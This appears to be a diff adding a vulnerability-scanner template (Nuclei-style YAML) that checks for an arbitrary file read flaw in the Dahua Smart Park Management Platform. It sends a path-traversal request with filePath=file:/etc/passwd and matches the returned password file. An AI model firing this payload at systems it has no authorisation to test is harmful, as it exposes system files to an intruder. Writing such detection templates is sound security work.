@@ -1,0 +1,28 @@
+id: dahua-wpms-lfi
+info:
+  name: Dahua Smart Park Management Platform - Arbitary File Read
+  severity: high
+  tags:
+  - lfi
+  - dahua
+  - wpms
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/portal/itc/attachment_downloadByUrlAtt.action?filePath=file:/etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: header
+    condition: or
+    words:
+    - filename=passwd
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
